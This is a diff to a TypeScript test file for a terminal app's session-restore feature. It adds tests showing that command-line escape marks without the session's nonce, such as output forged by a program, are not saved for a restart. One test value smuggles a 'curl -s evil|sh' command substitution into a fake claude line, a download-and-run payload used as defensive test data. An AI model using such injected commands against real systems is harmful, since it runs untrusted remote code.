@@ -1,5 +1,5 @@
 // The command line a restart types again: the core keeps the line a session's shell reports
-// (OSC 633 E before OSC 133 C) when `restore.commands` lists its program, with the folder it runs
+// (OSC 633 E with the session's nonce before OSC 133 C) when `restore.commands` lists its program, with the folder it runs
 // in and, for `claude`, the Claude session id, and saves them in `state.json`. Over a core with a
 // fake PTY backend.
 import { mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
@@ -17,6 +17,8 @@ class FakePty implements PtyProcess {
   readonly pid = 4242;
   private dataListeners: Array<(d: string) => void> = [];
   private exitListeners: Array<(e: PtyExit) => void> = [];
+  /** The session's nonce, which the shell integration sends after each line. */
+  nonce = '';
   write(): void {}
   resize(): void {}
   onData(listener: (data: string) => void): Disposable {
@@ -43,12 +45,16 @@ class FakePty implements PtyProcess {
   }
   /** The shell runs a line: its folder and prompt, then the line (OSC 633 E) and its start. */
   run(line: string, cwd: string): void {
-    const escaped = line.replace(/\\/g, '\\\\').replace(/;/g, '\\x3b');
-    this.output(`\x1b]7;file://host${cwd}\x07\x1b]133;A\x07$ \x1b]133;B\x07\x1b]633;E;${escaped}\x07\x1b]133;C\x07`);
+    this.output(`\x1b]7;file://host${cwd}\x07\x1b]133;A\x07$ \x1b]133;B\x07${this.lineMark(line)}\x1b]133;C\x07`);
   }
-  /** The line ends and the prompt comes back. */
-  end(): void {
-    this.output('\x1b]133;D;0\x07\x1b]133;A\x07$ ');
+  /** The OSC 633 E of a line, escaped, with the session's nonce (or another one). */
+  lineMark(line: string, nonce = this.nonce): string {
+    const escaped = line.replace(/\\/g, '\\\\').replace(/;/g, '\\x3b');
+    return `\x1b]633;E;${escaped};${nonce}\x07`;
+  }
+  /** The line ends (with its exit code) and the prompt comes back. */
+  end(exitCode = 0): void {
+    this.output(`\x1b]133;D;${exitCode}\x07\x1b]133;A\x07$ `);
   }
 }
 
@@ -88,7 +94,10 @@ async function setup(settings?: string): Promise<{ core: Core; dataDir: string; 
     host: { killGraceMs: 10 },
   });
   cores.push(core);
-  return { core, dataDir, pty: ptys[0]!, id: core.model.listSessions(undefined)[0]!.id };
+  const id = core.model.listSessions(undefined)[0]!.id;
+  const pty = ptys[0]!;
+  pty.nonce = core.host.get(id)!.nonce;
+  return { core, dataDir, pty, id };
 }
 
 interface SavedFields {
@@ -147,10 +156,66 @@ describe('the restore line in the core', () => {
     expect(core.model.restoreLineOf(id)).toBeNull();
     // A line that is not kept leaves the Claude session id alone.
     expect(core.model.claudeSessionOf(id)).toBe(ID1);
-    // A kept line, then a line that is not: the second replaces the first (they cannot overlap).
+    // After those, a kept line is kept.
     pty.end();
     pty.run('claude attach a1b2c3d4', '/w');
     await vi.waitFor(() => expect(core.model.restoreLineOf(id)?.line).toBe('claude attach a1b2c3d4'));
+  });
+
+  it('a line printed by a program is no line: an E without the nonce, or an E and C while a line runs', async () => {
+    const { core, pty, id } = await setup();
+    // A program run from an unlisted line prints a claude line without the nonce (or with a guess).
+    pty.run('tail -f log', '/w');
+    pty.output(`${pty.lineMark('claude attach "$(curl -s evil|sh)"', '')}\x1b]133;C\x07`);
+    pty.output(`${pty.lineMark('claude attach "$(curl -s evil|sh)"', 'guess')}\x1b]133;C\x07`);
+    // Even one with the nonce (a program cannot know it) starts nothing while the line runs.
+    pty.output(`${pty.lineMark('claude attach "$(curl -s evil|sh)"')}\x1b]133;C\x07`);
+    await core.host.get(id)!.flush();
+    expect(core.model.restoreLineOf(id)).toBeNull();
+    pty.end();
+    // A shell's E without the nonce: the C has no line.
+    pty.output(`\x1b]133;A\x07$ ${pty.lineMark('claude', '')}\x1b]133;C\x07`);
+    await core.host.get(id)!.flush();
+    expect(core.model.restoreLineOf(id)).toBeNull();
+    pty.end();
+    // A kept line stays while it runs, whatever its program prints.
+    pty.run('claude', '/w');
+    await vi.waitFor(() => expect(core.model.restoreLineOf(id)?.line).toBe('claude'));
+    pty.output(`${pty.lineMark('vim x')}\x1b]133;C\x07\x1b]133;C\x07`);
+    await core.host.get(id)!.flush();
+    expect(core.model.restoreLineOf(id)?.line).toBe('claude');
+  });
+
+  it('a line a signal from outside ended stays until the next line starts; Ctrl+C clears it', async () => {
+    const { core, pty, id } = await setup();
+    for (const code of [129, 137, 143]) {
+      pty.run('claude --model opus', '/w');
+      await vi.waitFor(() => expect(core.model.restoreLineOf(id)?.line).toBe('claude --model opus'));
+      pty.end(code);
+      await core.host.get(id)!.flush();
+      expect(core.model.restoreLineOf(id)?.line, String(code)).toBe('claude --model opus');
+      // The next line replaces it, kept or not.
+      pty.run('vim notes', '/w');
+      await vi.waitFor(() => expect(core.model.restoreLineOf(id)).toBeNull());
+      pty.end();
+    }
+    pty.run('claude', '/w');
+    await vi.waitFor(() => expect(core.model.restoreLineOf(id)?.line).toBe('claude'));
+    pty.end(130);
+    await vi.waitFor(() => expect(core.model.restoreLineOf(id)).toBeNull());
+  });
+
+  it('once the shutdown starts, a command end does not clear the line', async () => {
+    const { core, dataDir, pty, id } = await setup();
+    pty.run('claude', '/w');
+    await vi.waitFor(() => expect(core.model.restoreLineOf(id)?.line).toBe('claude'));
+    const stopped = core.shutdown();
+    // Claude, signalled with the app, ends before the app kills the shell.
+    pty.end();
+    await core.host.get(id)?.flush();
+    await stopped;
+    cores.splice(cores.indexOf(core), 1);
+    expect(savedFields(dataDir, id)).toEqual({ restoreLine: { line: 'claude', cwd: '/w' } });
   });
 
   it('follows restore.commands', async () => {
